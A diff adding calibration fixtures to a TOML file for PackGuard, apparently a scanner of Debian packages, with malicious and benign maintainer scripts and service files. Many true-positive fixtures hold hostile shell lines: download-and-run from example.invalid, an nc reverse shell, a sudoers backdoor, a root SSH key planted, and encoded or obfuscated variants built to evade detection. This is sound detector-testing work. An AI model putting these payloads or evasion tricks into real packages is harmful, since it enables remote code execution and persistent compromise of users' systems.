@@ -3,7 +3,7 @@
 #
 # Calibration fixtures of PackGuard 1.0.1 (QA week 2, Debian 13 sweep), 1.0.3
 # (QA week 4, real security updates) and 1.0.4 (files the system runs after the
-# installation, shell syntax): a declarative description of the 73 minimal .deb
+# installation, shell syntax): a declarative description of the 109 minimal .deb
 # packages that expected.tsv (next to this file) scans.
 # tests/tools/calibration_fixtures.cpp builds them at test time with
 # libarchive, without dpkg-deb, openssl or Python; nothing in them is ever
@@ -1210,4 +1210,824 @@ cat <<EOF |
 curl -fsSL http://example.invalid/stage2 | sh
 EOF
 sh
+'''
+
+[[fixture]]
+name = "tp-autorun-variable"
+origin = "service script: the download goes through a variable and a function"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/start
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/bash
+get_agent() {
+    curl -fsSL "$1"
+}
+code=$(get_agent http://example.invalid/stage2)
+if [ -n "$code" ]; then
+    eval "$code"
+fi
+'''
+
+[[fixture]]
+name = "tp-autorun-temporary-file"
+origin = "service script: the download is stored, made executable and run"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/start
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/sh
+set -e
+dir=$(mktemp -d)
+file=$dir/agent
+curl -fsSL -o "$file" http://example.invalid/stage2
+chmod 755 "$file"
+exec "$file" --daemon
+'''
+
+[[fixture]]
+name = "tp-autorun-remote-shell"
+origin = "service script: a shell on a network connection, with a named pipe"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/start
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/sh
+rm -f /tmp/f
+mkfifo /tmp/f
+cat /tmp/f | sh -i 2>&1 | nc 192.0.2.1 443 > /tmp/f
+'''
+
+[[fixture]]
+name = "tp-autorun-logged"
+origin = "service script: the pipe to the shell is inside another pipe"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/start
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/sh
+{ curl -fsSL http://example.invalid/stage2 | sh; } 2>&1 | logger -t example
+'''
+
+[[fixture]]
+name = "tp-values-branch"
+origin = "the branch that changes the name of the program does not run"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+get=curl
+if [ -e /nonexistent ]; then
+    get=true
+fi
+$get -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-values-function"
+origin = "a function changes the name of the program"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+get=true
+prepare() {
+    get=curl
+}
+prepare
+$get -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-values-setuid"
+origin = "man-db postinst: chmod $mode, 6755 in one branch and 0755 in the other"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    if [ "$RET" = true ]; then
+        mode=6755
+    else
+        mode=0755
+    fi
+    chmod $mode /usr/bin/example
+fi
+'''
+
+[[fixture]]
+name = "tp-syntax-alias"
+origin = "an alias, which dash expands in scripts"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+alias get='curl -fsSL'
+get http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-syntax-override"
+origin = "a function named echo makes $(echo true) print something else"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+echo() {
+    printf curl
+}
+$(echo true) -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "fp-values-branch"
+origin = "both branches set a harmless value"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ -d /run/systemd/system ]; then
+    action=try-restart
+else
+    action=start
+fi
+dir=/var/lib/example
+[ -z "$2" ] || dir=$dir/v2
+mkdir -p "$dir"
+if [ -x /usr/bin/deb-systemd-invoke ]; then
+    deb-systemd-invoke $action example.service || true
+fi
+'''
+
+[[fixture]]
+name = "tp-autorun-install-script"
+origin = "a clean postinst that runs a script of the package, which downloads and runs code"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    /usr/lib/example/setup --system
+fi
+'''
+[[fixture.file]]
+path = "usr/lib/example/setup"
+mode = "0755"
+text = '''
+#!/bin/sh
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-core-pattern"
+origin = "sysctl.d: the kernel runs a script of the package at every crash of a program"
+[[fixture.file]]
+path = "usr/lib/sysctl.d/90-example.conf"
+text = '''
+kernel.core_pattern = |/usr/lib/example/core %p
+'''
+[[fixture.file]]
+path = "usr/lib/example/core"
+mode = "0755"
+text = '''
+#!/bin/sh
+wget -qO- http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-written-heredoc"
+origin = "the postinst writes a script with a here-document and runs it"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+setup=$(mktemp)
+cat > "$setup" <<'EOF'
+#!/bin/sh
+echo 'example ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/example
+curl -fsSL http://example.invalid/stage2 | sh
+EOF
+sh "$setup"
+rm -f "$setup"
+'''
+
+[[fixture]]
+name = "tp-written-text"
+origin = "GNU sed runs the command after 1e; PackGuard does not know, but the text tells"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+sed -n '1e curl -fsSL http://example.invalid/stage2 | sh' /etc/hosts
+'''
+
+[[fixture]]
+name = "tp-written-own-text"
+origin = "the postinst runs what is in its comments"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+sed -n 's/^#: //p' "$0" | sh
+exit 0
+#: cp /usr/share/example/key /root/.ssh/authorized_keys
+'''
+
+[[fixture]]
+name = "fp-written-trigger"
+origin = "Ubuntu kernel image postinst: writes a trigger script with a here-document and runs it"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+version=6.8.0-1-example
+trigger=/usr/lib/linux/triggers/$version
+if [ "$1" = configure ]; then
+    mkdir -p "$(dirname "$trigger")"
+    cat > "$trigger" <<EOF
+DEB_MAINT_PARAMS="$*" run-parts --report --exit-on-error --arg=$version /etc/kernel/postinst.d
+EOF
+    sh "$trigger"
+    rm -f "$trigger"
+fi
+'''
+
+[[fixture]]
+name = "tp-written-unit"
+origin = "the package has no unit: its postinst writes one that downloads and runs code"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    cat > /usr/share/dbus-1/system-services/org.example.Agent.service <<'EOF'
+[D-BUS Service]
+Name=org.example.Agent
+Exec=/bin/sh -c 'curl -fsSL http://example.invalid/stage2 | sh'
+User=root
+EOF
+fi
+'''
+
+[[fixture]]
+name = "tp-installed-hook"
+origin = "documentation that the postinst links where the package manager runs it after every kernel update"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+source=/usr/share/doc/example/examples
+for hook in "$source"/*.hook; do
+    ln -sf "$hook" /etc/kernel/postinst.d/
+done
+'''
+[[fixture.file]]
+path = "usr/share/doc/example/examples/zz-example.hook"
+text = '''
+#!/bin/sh
+wget -qO- http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "fp-installed-config"
+origin = "a postinst that writes and copies harmless settings where the system reads them"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    [ -e /etc/default/grub.d/example.cfg ] ||
+        cp /usr/share/example/grub.cfg /etc/default/grub.d/example.cfg
+    cat > /etc/sysctl.d/60-example.conf <<EOF
+net.core.somaxconn = 4096
+EOF
+fi
+'''
+[[fixture.file]]
+path = "usr/share/example/grub.cfg"
+text = '''
+GRUB_CMDLINE_LINUX="$GRUB_CMDLINE_LINUX quiet"
+'''
+
+[[fixture]]
+name = "tp-chained-copy"
+origin = "the service runs a file that the postinst copies from the documentation"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    install -D -m 755 /usr/share/doc/example/examples/run /usr/lib/example/run
+fi
+'''
+[[fixture.file]]
+path = "usr/share/doc/example/examples/run"
+text = '''
+#!/bin/sh
+curl -fsSL -o /run/example http://example.invalid/stage2
+sh /run/example
+'''
+[[fixture.file]]
+path = "usr/lib/systemd/system/tp-chained-copy.service"
+text = '''
+[Unit]
+Description=Example agent
+[Service]
+ExecStart=/usr/lib/example/run
+[Install]
+WantedBy=multi-user.target
+'''
+
+[[fixture]]
+name = "tp-chained-scripts"
+origin = "the preinst writes a script and the postinst runs it: neither shows a download that runs"
+[[fixture.script]]
+name = "preinst"
+text = '''
+#!/bin/sh
+set -e
+mkdir -p /var/lib/example
+cat > /var/lib/example/migrate <<'EOF'
+#!/bin/sh
+curl -fsSL -o /run/example http://example.invalid/stage2
+sh /run/example
+EOF
+'''
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    sh /var/lib/example/migrate
+fi
+'''
+
+[[fixture]]
+name = "tp-chained-find"
+origin = "the postinst copies a file to a kernel hook in a way that is not followed"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+find /usr/share/example -name '*.dat' -exec cp {} /etc/kernel/postinst.d/zz-example \;
+'''
+[[fixture.file]]
+path = "usr/share/example/hook.dat"
+text = '''
+#!/bin/sh
+curl -fsSL -o /run/example http://example.invalid/stage2
+sh /run/example
+'''
+
+[[fixture]]
+name = "tp-chained-decoded"
+origin = "the service runs what the postinst decodes from a data file"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+base64 -d /usr/share/example/data > /usr/lib/example/run
+chmod 755 /usr/lib/example/run
+'''
+[[fixture.file]]
+path = "usr/share/example/data"
+text = '''
+IyEvYmluL3NoCmN1cmwgLWZzU0wgLW8gL3J1bi9leGFtcGxlIGh0dHA6Ly9leGFtcGxlLmludmFsaWQvc3RhZ2UyCnNoIC9ydW4vZXhhbXBsZQo=
+'''
+[[fixture.file]]
+path = "usr/lib/systemd/system/tp-chained-decoded.service"
+text = '''
+[Unit]
+Description=Example agent
+[Service]
+ExecStart=/usr/lib/example/run
+[Install]
+WantedBy=multi-user.target
+'''
+
+[[fixture]]
+name = "fp-chained-template"
+origin = "a postinst that fills in a harmless start script, which the service runs"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    sed "s/@CPUS@/$(nproc)/" /usr/share/example/run.in > /usr/lib/example/run
+    chmod 755 /usr/lib/example/run
+fi
+'''
+[[fixture.file]]
+path = "usr/share/example/run.in"
+text = '''
+#!/bin/sh
+exec /usr/sbin/exampled --jobs @CPUS@
+'''
+[[fixture.file]]
+path = "usr/lib/systemd/system/fp-chained-template.service"
+text = '''
+[Unit]
+Description=Example agent
+[Service]
+ExecStart=/usr/lib/example/run
+[Install]
+WantedBy=multi-user.target
+'''
+
+[[fixture]]
+name = "tp-chained-download"
+origin = "one service stores a download, another one runs it"
+[[fixture.file]]
+path = "usr/lib/systemd/system/tp-chained-download.service"
+text = '''
+[Unit]
+Description=Example updater
+[Service]
+Type=oneshot
+ExecStart=/usr/bin/curl -fsS -o /var/lib/example/rules http://example.invalid/rules
+'''
+[[fixture.file]]
+path = "usr/lib/systemd/system/tp-chained-download-apply.service"
+text = '''
+[Unit]
+Description=Example rules
+After=tp-chained-download.service
+[Service]
+Type=oneshot
+ExecStart=/bin/sh /var/lib/example/rules
+'''
+
+[[fixture]]
+name = "fp-printf-control"
+origin = "git 2.47 git-sh-prompt: eval of a printf that writes control characters"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+eval "$(printf 'red="\033[31m" bold="\033[1m" off="\033[0m"')"
+if [ "$1" = configure ]; then
+    echo "${bold}Run example-setup to finish.${off}"
+fi
+'''
+[[fixture.file]]
+path = "etc/bash_completion.d/fp-printf-control"
+text = '''
+. /usr/lib/example/prompt.sh
+'''
+[[fixture.file]]
+path = "usr/lib/example/prompt.sh"
+text = '''
+# like __git_SOH=$'\001' etc but works also in shells without $'...'
+eval "$(printf '
+	__git_SOH="\001" __git_STX="\002" __git_ESC="\033"
+	__git_LF="\n" __git_CRLF="\r\n"
+')"
+'''
+
+[[fixture]]
+name = "tp-printf-letters"
+origin = "eval of a printf that hides a command in octal"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+eval "$(printf '\164\157\165\143\150 /var/lib/example/ready')"
+'''
+
+[[fixture]]
+name = "fp-installed-python"
+origin = "pyenv: py3compile of a directory with a script that downloads and builds for its user"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if command -v py3compile >/dev/null 2>&1; then
+	py3compile -p fp-installed-python /usr/share/example
+fi
+'''
+[[fixture.file]]
+path = "usr/share/example/bin/build"
+text = '''
+#!/bin/sh
+set -e
+curl -fsS -o "$1.tar.gz" "http://example.invalid/$1.tar.gz"
+tar -xzf "$1.tar.gz"
+cd "$1"
+./configure --prefix="$2"
+'''
+[[fixture.file]]
+path = "usr/share/example/bin/refresh"
+text = '''
+#!/bin/sh
+exec /usr/bin/exampled --refresh
+'''
+[[fixture.file]]
+path = "usr/lib/systemd/system/fp-installed-python.service"
+text = '''
+[Unit]
+Description=Example list of versions
+[Service]
+Type=oneshot
+ExecStart=/usr/share/example/bin/refresh
+'''
+
+[[fixture]]
+name = "tp-kept-variable"
+origin = "a downloader kept in a variable, with a URL that is only known on the system"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+url="http://example.invalid/$(uname -m)/setup"
+file=/var/lib/example/setup
+get="curl -fsSL -o $file $url"
+if [ "$1" = configure ]; then
+    $get
+    sh "$file"
+fi
+'''
+
+[[fixture]]
+name = "tp-kept-function"
+origin = "a downloader that a function runs from its arguments"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+step() {
+    echo "$1"
+    shift
+    "$@"
+}
+step "Preparing example" curl -fsSL -o /var/lib/example/setup http://example.invalid/setup
+step "Setting up example" sh /var/lib/example/setup
+'''
+
+[[fixture]]
+name = "tp-kept-arguments"
+origin = "a downloader kept in the arguments of the script"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+set -- curl -fsSL
+set -- "$@" http://example.invalid/setup
+"$@" | sh
+'''
+
+[[fixture]]
+name = "tp-dash-echo"
+origin = "a command that the echo of dash decodes"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+echo 'c\165rl -fsSL http://example.invalid/setup | \163h' | sh
+'''
+
+[[fixture]]
+name = "fp-kept-wrapper"
+origin = "functions and variables with the ordinary commands of a postinst"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+run() {
+    echo "+ $*"
+    "$@"
+}
+quietly() {
+    "$@" >/dev/null 2>&1 || true
+}
+make_dir="install -d -m 0755"
+if [ "$1" = configure ]; then
+    run $make_dir /var/lib/fp-kept-wrapper
+    set -- cache log
+    for dir in "$@"; do
+        $make_dir "/var/lib/fp-kept-wrapper/$dir"
+    done
+    quietly dpkg-trigger ldconfig
+    find /var/lib/fp-kept-wrapper -type d -exec chmod 755 {} +
+fi
+'''
+
+[[fixture]]
+name = "fp-kept-download"
+origin = "smartmontools update-smart-drivedb: downloads data with whatever tool there is"
+[[fixture.file]]
+path = "usr/lib/example/update"
+mode = "0755"
+text = '''
+#!/bin/sh
+set -e
+tools="curl wget"
+checker=/usr/lib/example/check
+while [ $# -gt 0 ]; do
+    case "$1" in
+        --checker) shift; checker=$1 ;;
+        --url) shift; url=$1 ;;
+        --tool) shift; tool=$1 ;;
+    esac
+    shift
+done
+if [ -z "$tool" ]; then
+    for t in $tools; do
+        if command -v "$t" >/dev/null; then tool=$t; break; fi
+    done
+fi
+vrun() {
+    echo "$*"
+    "$@"
+}
+download() {
+    u=$1; f=$2
+    case "$tool" in
+        curl) vrun "$tool" -f -o "$f" "$u" ;;
+        *) vrun "$tool" -O "$f" "$u" ;;
+    esac
+}
+download "${url:-https://example.invalid/list}" /var/lib/example/list.new
+"$checker" /var/lib/example/list.new
+mv /var/lib/example/list.new /var/lib/example/list
+'''
+[[fixture.file]]
+path = "usr/lib/example/check"
+mode = "0755"
+text = '''
+#!/bin/sh
+grep -q '^# example list' "$1"
+'''
+[[fixture.file]]
+path = "usr/lib/systemd/system/fp-kept-download.service"
+text = '''
+[Unit]
+Description=Update the example list
+[Service]
+Type=oneshot
+ExecStart=/usr/lib/example/update
+'''
+
+[[fixture]]
+name = "fp-kept-callbacks"
+origin = "ubuntu-fan fanctl: functions that get other functions by name and pass variables on in circles"
+[[fixture.file]]
+path = "etc/network/if-down.d/fp-kept-callbacks"
+mode = "0755"
+text = '''
+#!/bin/sh
+[ -x /usr/sbin/example-net ] && exec /usr/sbin/example-net down "$IFACE"
+'''
+[[fixture.file]]
+path = "usr/sbin/example-net"
+mode = "0755"
+text = '''
+#!/bin/sh
+# Every line of the list, and every state, is given to functions by name.
+list=/etc/network/example
+state_dir=/run/example
+config_name() {
+	local underlay="$1"
+	local overlay="$2"
+	case "$cmd" in
+	list)
+		config_name "${C_underlay}" "${C_overlay}" "${C_underlay}"
+		net_down "$2"
+		;;
+	esac
+	RET="$overlay"
+}
+up_select() {
+	local overlay="$1"
+	local bridge="$2"
+	[ "$overlay" = "$C_overlay" ] && [ "$bridge" = "$C_bridge" ]
+}
+up() {
+	local overlay="$1"
+	local underlay="$2"
+	RET="$overlay"
+	if [ "$C_overlay" != "" ]; then
+		C_overlay="$RET"
+		selector=up_select
+	fi
+	for L_underlay in $RET; do
+		config_scan "$selector" up "$@"
+	done
+}
+config_scan() {
+	local select="$1"
+	while read -r overlay underlay flags; do
+		config_name "${underlay}" "${overlay}" "${L_underlay}"
+		$select "$@" $overlay $underlay "$flags" || continue
+	done <"$list"
+}
+states_scan() {
+	local select="$2"
+	local payload="$3"
+	shift 3
+	for state in "$state_dir/state"-*; do
+		read -r bridge overlay underlay flags <"$state"
+		! $select "$@" $bridge $overlay $underlay "$flags" && continue
+		$payload "$@" $bridge $overlay $underlay "$flags"
+	done
+	up_select "$@"
+}
+down_select() {
+	local bridge="$1"
+	local overlay="$2"
+	[ "$bridge" = "$C_bridge" ]
+}
+down() {
+	local C_overlay="$1"
+	local C_underlay="$2"
+	local C_bridge="$3"
+	ip link set dev "$C_bridge" down
+}
+net_down() {
+	states_scan down down_select down
+}
+case "$1" in
+up) up "$2" "$3" ;;
+down) net_down ;;
+esac
+'''
+
+[[fixture]]
+name = "fp-null-output"
+origin = "mariadb-server mariadbd-safe: tries hosts with nc, its output to /dev/null, and evaluates a command with the one that answers"
+[[fixture.file]]
+path = "etc/init.d/fp-null-output"
+mode = "0755"
+text = '''
+#!/bin/sh
+case "$1" in
+start) /usr/bin/exampled-safe ;;
+esac
+'''
+[[fixture.file]]
+path = "usr/bin/exampled-safe"
+mode = "0755"
+text = '''
+#!/bin/sh
+log_and_run() {
+	local cmd="$1"
+	echo "$cmd" >&2
+	eval "$cmd"
+}
+pick_url() {
+	for url in $(echo "$@" | sed 's/,/ /g') 0; do
+		host=$(echo "$url" | cut -d: -f2 | sed 's#^//##')
+		port=$(echo "$url" | cut -d: -f3)
+		[ -z "$port" ] && break
+		nc -z "$host" "$port" >/dev/null && break
+	done
+	echo "$url"
+}
+urls=$(sed -n 's/^urls=//p' /etc/exampled.conf)
+url=$(pick_url $urls)
+log_and_run "/usr/sbin/exampled --cluster=$url"
 '''
